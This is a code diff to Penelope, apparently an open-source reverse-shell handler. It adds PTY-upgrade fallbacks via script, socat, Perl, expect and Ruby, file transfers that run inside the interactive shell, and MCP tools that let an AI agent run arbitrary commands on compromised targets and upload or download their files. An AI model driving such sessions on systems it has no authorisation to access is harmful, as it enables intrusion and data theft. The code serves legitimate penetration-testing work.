@@ -945,7 +945,7 @@ class MainMenu(BetterCMD):
 			"Session Operations":['run', 'upload', 'download', 'open', 'maintain', 'spawn', 'upgrade', 'exec', 'script', 'portfwd'],
 			"Session Management":['sessions', 'use', 'interact', 'kill', 'dir|.'],
 			"Shell Management"  :['listeners', 'payloads', 'connect', 'Interfaces'],
-			"Miscellaneous"     :['help', 'modules', 'history', 'cd', 'lcd', 'reset', 'reload', 'SET', 'DEBUG', 'exit|quit|q|Ctrl+D']
+			"Miscellaneous"     :['help', 'modules', 'history', 'cd', 'lcd', 'reset', 'reload', 'config', 'SET', 'DEBUG', 'exit|quit|q|Ctrl+D']
 		}
 
 	@property
@@ -1778,9 +1778,70 @@ class MainMenu(BetterCMD):
 	def do_reload(self, line):
 		"""
 
-		Reload the rc file
+		Reload the config.json and rc files
 		"""
 		load_rc()
+
+	def do_config(self, line):
+		"""
+		[init|path|reload]
+		Show or create the user config file (~/.penelope/config.json)
+
+		The JSON config can set any Penelope option and keybindings:
+
+			{
+			  "options": { "default_listener_port": 4444 },
+			  "keybindings": {
+			    "detach": "F12",
+			    "menu_shortcuts": { "Ctrl+L": "sessions", "Ctrl+K": "kill" }
+			  },
+			  "mcp": { "host": "127.0.0.1", "port": 0, "token": "" }
+			}
+
+		Examples:
+
+			config		Show the config path and active keybindings
+			config init	Create a template config.json
+			config reload	Reload config.json and peneloperc
+		"""
+		path = config_path()
+		arg = (line or '').strip().lower()
+		if arg in ('init', 'create', 'template'):
+			if path.exists():
+				cmdlogger.warning(f"Config already exists: {path}")
+				return
+			template = {
+				"options": {},
+				"keybindings": {
+					"detach": options.escape.get('key', 'F12'),
+					"menu_shortcuts": {
+						"Ctrl+L": "sessions",
+						"Ctrl+K": "kill"
+					}
+				},
+				"mcp": {}
+			}
+			try:
+				path.parent.mkdir(parents=True, exist_ok=True)
+				fd = os.open(path, os.O_WRONLY | os.O_CREAT | os.O_EXCL, 0o600)
+				with os.fdopen(fd, 'w', encoding='utf-8') as f:
+					json.dump(template, f, indent=2)
+					f.write('\n')
+				cmdlogger.info(f"Created config template: {paint(path).yellow}")
+			except OSError as e:
+				logger.error(f"Cannot create {path}: {e}")
+		elif arg in ('reload', 'load'):
+			load_rc()
+			cmdlogger.info("Config reloaded")
+		else:
+			print(f"Config file: {path}" + (" (exists)" if path.exists() else " (not found)"))
+			print(f"Detach key: {options.escape.get('key')} ({options.escape.get('sequence')!r})")
+			if _menu_keybindings:
+				print("Menu shortcuts:")
+				for key, command in _menu_keybindings:
+					print(f"  {key} -> {command}")
+			else:
+				print("Menu shortcuts: none")
 
 	def do_SET(self, line):
 		"""
@@ -2168,6 +2229,19 @@ class Core:
 
 						data = os.read(sys.stdin.fileno(), options.network_buffer_size)
 
+						escape = options.escape
+						is_escape = data == escape.get('sequence') or data in (escape.get('alternates') or ())
+
+						# While an MCP tool drives the interactive shell, the user's
+						# keystrokes would interleave with the captured command/output.
+						if getattr(session, 'mcp_executing', False):
+							if is_escape:
+								session.detach()
+							elif not getattr(session, '_mcp_input_warned', False):
+								logger.warning("MCP is executing a command in this session; keyboard input is ignored until it finishes")
+								session._mcp_input_warned = True
+							continue
+
 						# Only Raw sessions need this. A PTY target turns bracketed paste
 						# on itself and relies on the markers arriving intact, e.g. vim
 						# suppressing auto-indent, bash not running a pasted newline.
@@ -2179,7 +2253,7 @@ class Core:
 						if session.subtype == 'cmd':
 							self._cmd = data
 
-						if data == options.escape['sequence']:
+						if is_escape:
 							#if session.alternate_buffer:
 							#	logger.error("(!) Exit the current alternate buffer program first")
 							#else:
@@ -2663,6 +2737,9 @@ class Session:
 			self.standalone_python = None
 			self.uploaded_paths = {}
 			self.attaching = False
+			self.mcp_executing = False
+			self._mcp_input_warned = False
+			self._tmp_live = None
 
 			core.rlist.append(self)
 
@@ -2855,7 +2932,7 @@ class Session:
 	@property
 	def has_persistent_shell(self):
 		if self._has_persistent_shell is None:
-			if self.OS != "Unix":
+			if self.OS != "Unix" or self.agent:
 				self._has_persistent_shell = True
 			else:
 				pid1 = self.exec("echo $$", value=True)
@@ -2936,10 +3013,10 @@ class Session:
 
 		return sanitize_meta(response) if response else ''
 
-	def write_access(self, directory):
+	def write_access(self, directory, agent_typing=False):
 		try:
 			if self.OS == 'Unix':
-				if self.agent:
+				if self.agent and not agent_typing:
 					if not self.exec(
 						f"stdout_stream << str(os.access(normalize_path({directory!r}), os.W_OK)).encode()",
 						python=True,
@@ -2948,7 +3025,7 @@ class Session:
 						logger.error(f"{directory}: Permission denied")
 						return False
 				else:
-					access = self.exec(f"[ -w {shlex.quote(directory)} ];echo $?", value=True)
+					access = self.exec(f"[ -w {shlex.quote(directory)} ];echo $?", value=True, agent_typing=agent_typing)
 					if not (isinstance(access, str) and access.strip().isdigit()):
 						logger.error(f"Cannot check write permissions for {directory}. Aborting...")
 						return None
@@ -2974,14 +3051,15 @@ class Session:
 
 		return True
 
-	def resolve_remote_path(self, path):
+	def resolve_remote_path(self, path, agent_typing=False):
 		if self.OS != 'Unix':
 			return path
 		resolved = self.exec(
 			f"_p={shell_expand_remote_path(path)} && "
 			f'case "$_p" in /*) cd "$_p";; *) cd {shlex.quote(self.cwd)} 2>/dev/null '
 			f'&& cd "$_p";; esac 2>/dev/null && pwd -P',
-			value=True
+			value=True,
+			agent_typing=agent_typing
 		)
 		return resolved if isinstance(resolved, str) and resolved.startswith('/') else None
 
@@ -3076,7 +3154,8 @@ class Session:
 						"tty", "echo", "base64", "wget", "curl", "tar",
 						"rm", "stty", "find", "nc", "gzip", "chmod",
 						"tr", "sed", "stat", "awk", "tail", "cut", "df", "id", "du",
-						"cat", "mkfifo", "grep", "mktemp"
+						"cat", "mkfifo", "grep", "mktemp",
+						"script", "perl", "socat", "expect", "ruby", "php", "lua", "node", "busybox"
 					]
 					response = self.exec(f'for i in {" ".join(binaries)}; do which $i 2>/dev/null || echo;done')
 					if response:
@@ -3105,29 +3184,31 @@ class Session:
 
 		return self._bin
 
+	def _find_tmp(self, agent_typing=False):
+		if self.OS == "Unix":
+			logger.debug("Trying to find a writable directory on target")
+			name = rand(10)
+			resolved = self.exec(
+				'for d in /dev/shm /tmp /var/tmp "$HOME" .; do '
+				f'(echo x > "$d/{name}") 2>/dev/null && '
+				f'{{ (cd "$d" && pwd); rm -f "$d/{name}"; break; }}; done',
+				value=True, agent_typing=agent_typing)
+			if isinstance(resolved, str) and resolved.startswith("/"):
+				logger.debug(f"Available writable directory on target: {paint(resolved).RED}")
+				return resolved
+			logger.warning(
+				"No writable directory found. Find one with:\n"
+				"    find / -type d -writable 2>/dev/null | head\n"
+				"then `cd` into it and retry.")
+			return False
+		elif self.OS == "Windows":
+			return self.exec("echo %TEMP%", force_cmd=True, value=True)
+		return None
+
 	@property
 	def tmp(self):
 		if self._tmp is None:
-			if self.OS == "Unix":
-				logger.debug("Trying to find a writable directory on target")
-				name = rand(10)
-				resolved = self.exec(
-					'for d in /dev/shm /tmp /var/tmp "$HOME" .; do '
-					f'(echo x > "$d/{name}") 2>/dev/null && '
-					f'{{ (cd "$d" && pwd); rm -f "$d/{name}"; break; }}; done',
-					value=True)
-				self._tmp = resolved if (isinstance(resolved, str) and resolved.startswith("/")) else False
-				if not self._tmp:
-					logger.warning(
-						"No writable directory found. Find one with:\n"
-						"    find / -type d -writable 2>/dev/null | head\n"
-						"then `cd` into it and retry.")
-				else:
-					logger.debug(f"Available writable directory on target: {paint(self._tmp).RED}")
-
-			elif self.OS == "Windows":
-				self._tmp = self.exec("echo %TEMP%", force_cmd=True, value=True)
-
+			self._tmp = self._find_tmp()
 		return self._tmp
 
 	@property
@@ -3820,6 +3901,141 @@ class Session:
 			elif not answer and not sys.stdin.isatty():
 				return False
 
+	def _detect_binary(self, name):
+		self.bin
+		if name in self._bin:
+			return self._bin[name] or ''
+		response = self.exec(
+			f"command -v {shlex.quote(name)} 2>/dev/null || which {shlex.quote(name)} 2>/dev/null",
+			value=True
+		)
+		if isinstance(response, str):
+			lines = [line.strip() for line in response.splitlines() if line.strip()]
+			if lines and lines[-1].startswith('/'):
+				return lines[-1]
+		return ''
+
+	def _pty_upgrade_attempt(self, cmd, marker, timeout=6):
+		was_echoing = self.echoing
+		self.echoing = False
+		try:
+			response = self.exec(
+				cmd,
+				raw=True,
+				expect_func=lambda data: marker in data,
+				timeout=timeout,
+			)
+		except Exception as e:
+			logger.debug(f"PTY upgrade attempt failed: {e}")
+			response = False
+		finally:
+			self.echoing = was_echoing
+		if not isinstance(response, bytes) or marker not in response:
+			return False
+		self.type = 'PTY'
+		self.pty_ready = True
+		self.interactive = True
+		self.echoing = True
+		self._has_persistent_shell = None
+		tail = response.split(marker, 1)[1]
+		self.prompt = tail.splitlines()[-1] if tail.strip() else b''
+		return True
+
+	def _perl_pty_script(self, shell, marker, rows, cols):
+		sh = shell.replace('\\', '\\\\').replace('"', '\\"').replace('$', '\\$').replace('@', '\\@')
+		return (
+			'use Fcntl;use POSIX;use IO::Handle;'
+			f'my $r={int(rows)};my $c={int(cols)};'
+			'sysopen(my $m,"/dev/ptmx",O_RDWR|O_NOCTTY) or die "ptmx:$!";'
+			'my $z=pack("i",0);ioctl($m,0x40045431,$z) or die "unlock:$!";'
+			'my $b=pack("i",0);ioctl($m,0x80045430,$b) or die "ptn:$!";'
+			'my $n=unpack("i",$b);my $sp="/dev/pts/$n";'
+			'ioctl($m,0x5414,pack("HH",$r,$c));'
+			'my $pid=fork();die "fork:$!" unless defined $pid;'
+			'if($pid==0){POSIX::setsid();'
+			'sysopen(my $s,$sp,O_RDWR|O_NOCTTY) or die "slave:$!";'
+			'ioctl($s,0x540E,0);'
+			'open(STDIN,"<&",$s) or die;open(STDOUT,">&",$s) or die;open(STDERR,">&",$s) or die;'
+			'close($m);'
+			f'syswrite(STDOUT,"{marker}\\n");'
+			f'exec("{sh}","-i") or die;'
+			'}'
+			'my $rin="";vec($rin,fileno(STDIN),1)=1;vec($rin,fileno($m),1)=1;'
+			'while(1){my $ro=$rin;last if select($ro,undef,undef,undef)<0;'
+			'if(vec($ro,fileno(STDIN),1)){my $buf;my $n=sysread(STDIN,$buf,8192);last unless defined $n&&$n>0;syswrite($m,$buf);}'
+			'if(vec($ro,fileno($m),1)){my $buf;my $n=sysread($m,$buf,8192);last unless defined $n&&$n>0;syswrite(STDOUT,$buf);}'
+			'}'
+		)
+
+	def _ruby_pty_script(self, shell, marker, rows, cols):
+		sh = shell.replace('\\', '\\\\').replace('"', '\\"')
+		return (
+			'require "pty";require "io/console";'
+			f'r,w,pid=PTY.spawn("/bin/sh","-c","echo {marker}; exec {sh}");'
+			f'begin;w.winsize=[{int(rows)},{int(cols)}];rescue;end;'
+			'$stdout.sync=true;'
+			'loop do;rd,=IO.select([$stdin,r]);'
+			'if rd.include?($stdin);d=$stdin.readpartial(8192) rescue break;w.write(d);end;'
+			'if rd.include?(r);d=r.readpartial(8192) rescue break;$stdout.write(d);end;'
+			'end'
+		)
+
+	def upgrade_pty_other(self):
+		if self.OS != 'Unix':
+			return False
+		shell = getattr(self, 'shell', None) or self.bin['bash'] or self.bin['sh']
+		if not shell:
+			return False
+		marker_str = f"PENELOPE_PTY_{rand(12)}"
+		marker = marker_str.encode()
+		rows, cols = shutil.get_terminal_size()
+		rows, cols = max(rows, 1), max(cols, 1)
+
+		def attempt(tool, cmd):
+			if self._pty_upgrade_attempt(cmd, marker):
+				logger.info(f"{EMOJIS['upgrade']} PTY upgraded via {paint(tool).green}")
+				self.get_shell_info()
+				return True
+			return False
+
+		inner = f"echo {marker_str}; exec {shell}"
+
+		if self._detect_binary('script'):
+			if self.system == 'Linux':
+				cmd = f"script -q -c {shlex.quote(inner)} /dev/null"
+			else:
+				cmd = f"script -q /dev/null /bin/sh -c {shlex.quote(inner)}"
+			if attempt('script', cmd):
+				return True
+
+		if self._detect_binary('socat'):
+			cmd = f"socat - SYSTEM:{shlex.quote(inner)},pty,stderr,setsid,sigint,sane,ctty"
+			if attempt('socat', cmd):
+				return True
+			cmd = f"socat - SYSTEM:{shlex.quote(inner)},pty,stderr,setsid,sigint,sane"
+			if attempt('socat', cmd):
+				return True
+
+		if self.system == 'Linux' and self._detect_binary('perl'):
+			script = self._perl_pty_script(shell, marker_str, rows, cols)
+			cmd = f"perl -e {shlex.quote(script)}"
+			if attempt('perl', cmd):
+				return True
+
+		if self._detect_binary('expect'):
+			tcl = f'spawn /bin/sh -c "echo {marker_str}; exec {shell}"; interact'
+			cmd = f"expect -c {shlex.quote(tcl)}"
+			if attempt('expect', cmd):
+				return True
+
+		if self._detect_binary('ruby'):
+			script = self._ruby_pty_script(shell, marker_str, rows, cols)
+			cmd = f"ruby -e {shlex.quote(script)}"
+			if attempt('ruby', cmd):
+				return True
+
+		return False
+
 	def upgrade(self):
 		self.upgrade_attempted = True
 		if self.OS == "Unix":
@@ -3842,6 +4058,8 @@ class Session:
 					self.type = 'Readline'
 					return True
 				logger.error("Could not spawn a persistent shell for upgrade")
+				if self.upgrade_pty_other():
+					return True
 				if readline:
 					self.type = 'Readline'
 					return True
@@ -3918,20 +4136,21 @@ class Session:
 					(self.directory / "standalone_python").write_text(self.standalone_python)
 				return True
 
-			if not self.upgrade_standalone_attempted:
+			if self.upgrade_pty_other():
+				return True
+
+			if not self.upgrade_standalone_attempted and not options.no_standalone_python:
 				self.upgrade_standalone_attempted = True
 				logger.error("Cannot deploy agent with remote Python. Select an action below:")
 				key = (self.system, self.arch, self.libc) if self.system == 'Linux' else (self.system, self.arch)
 				dyn_key = PYTHON_STANDALONE_BINARIES.get(key)
 				python_binary = self._deploy_standalone_python(dyn_key)
-				if not python_binary:
-					logger.error(f'Failed to deploy standalone python for {self.system} {self.arch} ({self.libc})')
-					return False
-
-				self.standalone_python = python_binary
-				self._can_deploy_agent = None
-				self._bin['python3'] = python_binary
-				return self.upgrade()
+				if python_binary:
+					self.standalone_python = python_binary
+					self._can_deploy_agent = None
+					self._bin['python3'] = python_binary
+					return self.upgrade()
+				logger.error(f'Failed to deploy standalone python for {self.system} {self.arch} ({self.libc})')
 
 			logger.error("Cannot deploy agent...")
 			if readline:
@@ -4003,7 +4222,7 @@ class Session:
 			return False
 
 		if self.type == 'PTY':
-			escape_key = options.escape['key']
+			escape_key = options.escape.get('key', 'F12')
 		elif self.type == 'Readline':
 			escape_key = 'Ctrl-D'
 		else:
@@ -4042,6 +4261,32 @@ class Session:
 		self._cwd = None
 		if self.agent:
 			self.exec(f"os.chdir({self.cwd!r})", python=True, value=True)
+
+	def refresh_live_info(self, timeout=None):
+		"""Refresh user, shell_pid and cwd from the interactive shell (same session)."""
+		if self.OS != 'Unix':
+			return False
+		if not self.agent and self.type != 'PTY' and not self.has_persistent_shell:
+			return False
+		cmd = 'printf "%s\\t%s\\t%s\\n" "$(id -un)" "$$" "$PWD"'
+		response = self.exec(cmd, value=True, agent_typing=True,
+			timeout=self.timeout_short if timeout is None else timeout)
+		if not isinstance(response, str):
+			return False
+		lines = [line for line in response.splitlines() if line.strip()]
+		if not lines:
+			return False
+		parts = lines[-1].split('\t')
+		if len(parts) != 3:
+			return False
+		user, pid, cwd = parts
+		if user:
+			self.user = sanitize_meta(user)
+		if pid.isdigit():
+			self.shell_pid = pid
+		if cwd.startswith('/'):
+			self._cwd = cwd
+		return True
 
 	def get_subtype(self):
 		response = self.exec("$PSVersionTable", expect_func=lambda x: b":\\" in x, raw=True)
@@ -4093,7 +4338,16 @@ class Session:
 	@persistent_shell_only
 	@prefer_agent
 	@require('tar', 'base64', 'tr', 'cut', 'du')
-	def download(self, remote_items, download_folder=None, reroot=False):
+	def download(self, remote_items, download_folder=None, reroot=False, same_session=False):
+		use_agent = self.agent and not same_session
+		if same_session and self.OS == 'Unix':
+			self.refresh_live_info()
+			def _exec(cmd, **kwargs):
+				if self.agent:
+					kwargs.setdefault('agent_typing', True)
+				return self.exec(cmd, **kwargs)
+		else:
+			_exec = self.exec
 		if self.OS == 'Windows' and remote_items.count('"') % 2:
 			remote_items += '"'
 		# Initialization
@@ -4119,7 +4373,7 @@ class Session:
 		if self.OS == 'Unix':
 			# Check for local available space
 			available_bytes = shutil.disk_usage(local_download_folder).free
-			if self.agent:
+			if use_agent:
 				block_size = os.statvfs(local_download_folder).f_frsize
 				response = self.exec(f"{GET_GLOB_SIZE}"
 					f"stdout_stream << str(get_glob_size({repr(remote_items)}, {block_size}, {repr(options.link_dereference)})).encode()",
@@ -4133,7 +4387,7 @@ class Session:
 					return []
 			else:
 				cmd = f"du -ck {' '.join(shell_escape_glob(os.path.normpath(os.path.join(self.cwd, part))) for part in shlex.split(remote_items))}"
-				response = self.exec(cmd, timeout=None, value=True)
+				response = _exec(cmd, timeout=None, value=True)
 				if not response:
 					logger.error("Cannot determine remote size")
 					return []
@@ -4153,7 +4407,7 @@ class Session:
 				return []
 
 			# Packing and downloading
-			if self.agent:
+			if use_agent:
 				stdin_stream = self.new_streamID
 				stdout_stream = self.new_streamID
 				stderr_stream = self.new_streamID
@@ -4231,7 +4485,7 @@ class Session:
 				tar_source, mode = stdout_stream, "r|gz"
 			else:
 				remote_items = ' '.join([shell_escape_glob(os.path.normpath(os.path.join(self.cwd, part))) for part in shlex.split(remote_items)])
-				remote_tmp = self.tmp
+				remote_tmp = self._find_tmp(agent_typing=True) if (same_session and self.agent) else self.tmp
 				if not remote_tmp:
 					logger.error("No writable directory available on target for download staging")
 					return []
@@ -4241,13 +4495,13 @@ class Session:
 				def remove_remote_download_temp():
 					if not self:
 						return False
-					removed = self.exec(f"rm -f -- {qtemp}; echo $?", value=True)
+					removed = _exec(f"rm -f -- {qtemp}; echo $?", value=True)
 					if isinstance(removed, str) and removed.strip() == "0":
 						self.uploaded_paths.pop(qtemp, None)
 						return True
 					return False
 				cmd = rf'tar -czf - {"-h " if options.link_dereference else ""}{remote_items}|base64|tr -d "\n" > {qtemp}'
-				response = self.exec(cmd, timeout=None, value=True)
+				response = _exec(cmd, timeout=None, value=True)
 				if response is False:
 					remove_remote_download_temp()
 					logger.error("Cannot create archive")
@@ -4255,7 +4509,7 @@ class Session:
 				errors = [line[5:] for line in response.splitlines() if line.startswith('tar: /')]
 				for error in errors:
 					logger.error(error)
-				send_size = self.exec(
+				send_size = _exec(
 					rf"_s=$( (stat -x {qtemp} 2>/dev/null || stat {qtemp} 2>/dev/null) "
 					rf"| sed -n 's/.*Size: \([0-9]*\).*/\1/p' 2>/dev/null ); "
 					rf'[ -n "$_s" ] && echo "$_s" || wc -c < {qtemp}',
@@ -4271,7 +4525,7 @@ class Session:
 				pbar = PBar(send_size, caption=f" {paint('⤷').softgreen} ", barlen=30, metric=Size, reverse=True)
 				b64data = io.BytesIO()
 				for offset in range(0, send_size, options.download_chunk_size):
-					response = self.exec(f"cut -c{offset + 1}-{offset + options.download_chunk_size} {qtemp}")
+					response = _exec(f"cut -c{offset + 1}-{offset + options.download_chunk_size} {qtemp}")
 					if response is False:
 						pbar.terminate()
 						logger.error("Download interrupted")
@@ -4295,7 +4549,7 @@ class Session:
 
 			# Local extraction
 			def cleanup_agent_download():
-				if not self.agent:
+				if not use_agent:
 					return True
 				for action in (
 					lambda: stdin_stream.write(b""),
@@ -4326,7 +4580,7 @@ class Session:
 				return []
 
 			pbar = None
-			if self.agent and remote_size:
+			if use_agent and remote_size:
 				pbar = PBar(remote_size, caption=f" {paint('⤷').softgreen} ", barlen=30, metric=Size, reverse=True)
 				_oread = tar.fileobj.read
 				def _read_pbar(*a, _oread=_oread, _pbar=pbar, **k):
@@ -4339,7 +4593,7 @@ class Session:
 			extraction_error = None
 			cleanup_complete = True
 			try:
-				extracted = safe_tar_extractall(tar, local_download_folder, streaming=self.agent, strip_prefixes=strip_prefixes)
+				extracted = safe_tar_extractall(tar, local_download_folder, streaming=use_agent, strip_prefixes=strip_prefixes)
 			except Exception as e:
 				extraction_error = e
 				if pbar:
@@ -4361,7 +4615,7 @@ class Session:
 			if pbar:
 				pbar.update(pbar.end)
 
-			if self.agent:
+			if use_agent:
 				# Get the remote absolute paths
 				response = self.exec(f"""
 				from glob import glob
@@ -4384,7 +4638,7 @@ class Session:
 					' printf "1\\t%s\\n" "$file";'
 					' else printf "0\\t%s\\n" "$file"; fi; done'
 				)
-				response = self.exec(cmd, timeout=None, value=True)
+				response = _exec(cmd, timeout=None, value=True)
 				if not response:
 					logger.error("Cannot get remote paths")
 					return []
@@ -4476,17 +4730,27 @@ class Session:
 	@persistent_shell_only
 	@prefer_agent
 	@require('base64', 'tar', 'cat')
-	def upload(self, local_items, remote_path=None, randomize_fname=False, url_to_bytes_fn=None):
+	def upload(self, local_items, remote_path=None, randomize_fname=False, url_to_bytes_fn=None, same_session=False):
+
+		use_agent = self.agent and not same_session
+		if same_session and self.OS == 'Unix':
+			self.refresh_live_info()
+			def _exec(cmd, **kwargs):
+				if self.agent:
+					kwargs.setdefault('agent_typing', True)
+				return self.exec(cmd, **kwargs)
+		else:
+			_exec = self.exec
 
 		url_to_bytes_fn = url_to_bytes_fn or url_to_bytes
 		destination = remote_path or self.cwd
 		if self.OS == 'Unix':
-			destination = self.resolve_remote_path(destination)
+			destination = self.resolve_remote_path(destination, agent_typing=same_session and self.agent)
 			if not destination:
 				logger.error(f"Cannot resolve remote destination: {remote_path or self.cwd}")
 				return []
 
-		if not self.write_access(destination):
+		if not self.write_access(destination, agent_typing=same_session and self.agent):
 			return []
 
 		# Initialization
@@ -4535,7 +4799,7 @@ class Session:
 		if self.OS == 'Unix':
 			# Get remote available space
 			remote_space = remote_block_size = None
-			if self.agent:
+			if use_agent:
 				response = self.exec(f"""
 				stats = os.statvfs(normalize_path({destination!r}))
 				stdout_stream << (str(stats.f_bavail) + ';' + str(stats.f_frsize)).encode()
@@ -4547,12 +4811,12 @@ class Session:
 						remote_block_size = int(remote_block_size)
 						remote_space = int(remote_available_blocks) * remote_block_size
 			else:
-				remote_block_size = self.exec(rf'stat -c "%o" {shlex.quote(destination)} 2>/dev/null || stat -f "%k" {shlex.quote(destination)}', value=True)
+				remote_block_size = _exec(rf'stat -c "%o" {shlex.quote(destination)} 2>/dev/null || stat -f "%k" {shlex.quote(destination)}', value=True)
 				if isinstance(remote_block_size, str) and remote_block_size.isdigit():
 					remote_block_size = int(remote_block_size)
 				else:
 					remote_block_size = None
-				remote_available_kb = self.exec(f"df -k {shlex.quote(destination)}|tail -1|awk '{{print $4}}'", value=True)
+				remote_available_kb = _exec(f"df -k {shlex.quote(destination)}|tail -1|awk '{{print $4}}'", value=True)
 				if isinstance(remote_available_kb, str) and remote_available_kb.isdigit():
 					remote_space = int(remote_available_kb) * 1024
 
@@ -4581,7 +4845,7 @@ class Session:
 					return []
 
 			# Start Uploading
-			if self.agent:
+			if use_agent:
 				size_tar = tarfile.open(fileobj=io.BytesIO(), mode='w', dereference=options.link_dereference)
 				def tar_data_size(path, arcname):
 					try:
@@ -4760,7 +5024,7 @@ class Session:
 				tar_buffer = io.BytesIO()
 				tar_destination, mode = tar_buffer, "r:gz"
 
-			level = self.compression_level if self.agent else 6
+			level = self.compression_level if use_agent else 6
 			_compression = {}
 			if sys.version_info >= (3, 12):
 				_compression['compresslevel'] = level
@@ -4798,11 +5062,11 @@ class Session:
 				tar.close()
 			except Exception as e:
 				logger.error(str(paint("<LOCAL>").yellow) + " " + str(paint(e).red))
-				if self.agent:
+				if use_agent:
 					cleanup_agent_upload()
 				return []
 
-			if self.agent:
+			if use_agent:
 				cleanup_complete = cleanup_agent_upload()
 				if not self:
 					if pbar:
@@ -4826,7 +5090,7 @@ class Session:
 				raw = tar_buffer.getvalue()
 				tar_buffer.close()
 				raw_size = len(raw)
-				remote_tmp = self.tmp
+				remote_tmp = self._find_tmp(agent_typing=True) if (same_session and self.agent) else self.tmp
 				if not remote_tmp:
 					logger.error("No writable directory available on target for upload staging")
 					return []
@@ -4837,7 +5101,7 @@ class Session:
 				def remove_remote_upload_temp():
 					if not self:
 						return False
-					removed = self.exec(f"rm -f -- {qtemp}; echo $?", value=True)
+					removed = _exec(f"rm -f -- {qtemp}; echo $?", value=True)
 					if isinstance(removed, str) and removed.strip() == "0":
 						self.uploaded_paths.pop(qtemp, None)
 						return True
@@ -4846,12 +5110,15 @@ class Session:
 				logger.trace(paint(f"⇥ Uploading to {destination}").cyan)
 				pbar = PBar(raw_size, caption=f" {paint('⤷').softorange} ", barlen=30, metric=Size)
 				slice_size = max(3, options.upload_chunk_size // 4 * 3)
+				if same_session and self.agent:
+					max_b64 = Messenger.MAX_PAYLOAD - 2048
+					slice_size = min(slice_size, max(3, (max_b64 // 4) * 3))
 				sent = 0
 				for offset in range(0, raw_size, slice_size):
 					chunk = base64.b64encode(raw[offset:offset + slice_size])
 					body = b"\n".join(chunks(chunk, 512)).decode()
 					term = "UP_" + rand(16)
-					response = self.exec(f"cat >> {qtemp} <<'{term}'\n{body}\n{term}\n:")
+					response = _exec(f"cat >> {qtemp} <<'{term}'\n{body}\n{term}\n:")
 					if response is False:
 						pbar.terminate()
 						logger.error("Upload interrupted")
@@ -4864,8 +5131,8 @@ class Session:
 				logger.debug(paint("--- Remote unpacking...").blue)
 				dest = f"-C {shlex.quote(destination)}"
 				cmd = f"{{ base64 -d 2>/dev/null || base64 -D; }} < {qtemp} | tar xz {dest} 2>&1; temp=$?"
-				response = self.exec(cmd, value=True)
-				exit_code = self.exec("echo $temp", value=True)
+				response = _exec(cmd, value=True)
+				exit_code = _exec("echo $temp", value=True)
 				if not remove_remote_upload_temp():
 					logger.warning(f"Remote temporary file may remain: {temp}")
 				if not (isinstance(exit_code, str) and exit_code.strip() == "0"):
@@ -6672,20 +6939,26 @@ class MCPServer:
 
 	TOOLS = [
 		{'name': 'list_sessions',
-		 'description': 'List all active reverse-shell sessions in Penelope.',
-		 'inputSchema': {'type': 'object', 'properties': {}, 'required': []},
+		 'description': 'List all active reverse-shell sessions in Penelope. user is cached from session start; pass refresh=true to query the live interactive shell (types a command into each session).',
+		 'inputSchema': {'type': 'object', 'properties': {
+			'refresh': {'type': 'boolean', 'description': 'Refresh live user/cwd for every session (default false).'}},
+			'required': []},
 		 'annotations': {'title': 'List sessions', 'readOnlyHint': True, 'openWorldHint': True}},
 		{'name': 'get_session_info',
-		 'description': 'Detailed info about one session (OS, shell, user, hostname, cwd, arch).',
+		 'description': 'Detailed info about one session (OS, shell, user, hostname, cwd, arch). By default it queries the live interactive shell so state changes such as "su root" or "cd" are visible.',
 		 'inputSchema': {'type': 'object',
-			'properties': {'session_id': {'type': 'integer', 'description': 'Numeric session ID.'}},
+			'properties': {'session_id': {'type': 'integer', 'description': 'Numeric session ID.'},
+				'refresh': {'type': 'boolean', 'description': 'Query the live shell for current user/cwd (default true).'}},
 			'required': ['session_id']},
 		 'annotations': {'title': 'Get session info', 'readOnlyHint': True, 'openWorldHint': True}},
 		{'name': 'exec_in_session',
-		 'description': 'Run a shell command in a session and return its output. WARNING: arbitrary command execution on the target.',
+		 'description': 'Run a shell command in a session and return its output. WARNING: arbitrary command execution on the target. By default (mode="session") the command is typed into the interactive shell, so it runs with the same user/cwd/env/state the human user sees (e.g. after "su root"). mode="agent" runs a forked sh -c from the Python agent instead (faster, isolated from interactive shell state).',
 		 'inputSchema': {'type': 'object',
 			'properties': {'session_id': {'type': 'integer', 'description': 'Numeric session ID.'},
-				'command': {'type': 'string', 'description': 'Shell command to run on the target.'}},
+				'command': {'type': 'string', 'description': 'Shell command to run on the target.'},
+				'mode': {'type': 'string', 'enum': ['session', 'agent'],
+					'description': 'session (default): type into the interactive shell; agent: fork from the Python agent.'},
+				'timeout': {'type': 'number', 'description': 'Timeout in seconds (default: session timeout_long).'}},
 			'required': ['session_id', 'command']},
 		 'annotations': {'title': 'Exec in session', 'readOnlyHint': False,
 			'destructiveHint': True, 'openWorldHint': True}},
@@ -6697,19 +6970,21 @@ class MCPServer:
 		 'annotations': {'title': 'Kill session', 'readOnlyHint': False,
 			'destructiveHint': True, 'idempotentHint': True, 'openWorldHint': True}},
 		{'name': 'upload_to_session',
-		 'description': 'Upload local file(s)/URL(s) to a session. local_path supports globs (shlex). remote_path defaults to session cwd.',
+		 'description': 'Upload local file(s)/URL(s) to a session. local_path supports globs (shlex). remote_path defaults to session cwd. By default (same_session=true) the transfer runs inside the interactive shell so it inherits the current user (e.g. root) and cwd.',
 		 'inputSchema': {'type': 'object',
 			'properties': {'session_id': {'type': 'integer', 'description': 'Numeric session ID.'},
 				'local_path': {'type': 'string', 'description': 'Local file path(s) or URL(s).'},
-				'remote_path': {'type': 'string', 'description': 'Remote directory (optional).'}},
+				'remote_path': {'type': 'string', 'description': 'Remote directory (optional).'},
+				'same_session': {'type': 'boolean', 'description': 'Run transfer in the interactive shell (default true).'}},
 			'required': ['session_id', 'local_path']},
 		 'annotations': {'title': 'Upload to session', 'readOnlyHint': False,
 			'destructiveHint': True, 'openWorldHint': True}},
 		{'name': 'download_from_session',
-		 'description': 'Download remote file(s) from a session (globs ok). Saved to the session downloads folder.',
+		 'description': 'Download remote file(s) from a session (globs ok). Saved to the session downloads folder. By default (same_session=true) the transfer runs inside the interactive shell so it inherits the current user (e.g. root) and cwd.',
 		 'inputSchema': {'type': 'object',
 			'properties': {'session_id': {'type': 'integer', 'description': 'Numeric session ID.'},
-				'remote_path': {'type': 'string', 'description': 'Remote file path(s) or glob(s).'}},
+				'remote_path': {'type': 'string', 'description': 'Remote file path(s) or glob(s).'},
+				'same_session': {'type': 'boolean', 'description': 'Run transfer in the interactive shell (default true).'}},
 			'required': ['session_id', 'remote_path']},
 		 'annotations': {'title': 'Download from session', 'readOnlyHint': False, 'openWorldHint': True}},
 	]
@@ -6758,18 +7033,53 @@ class MCPServer:
 			raise ValueError(f'session {sid} not found')
 		return s
 
+	@staticmethod
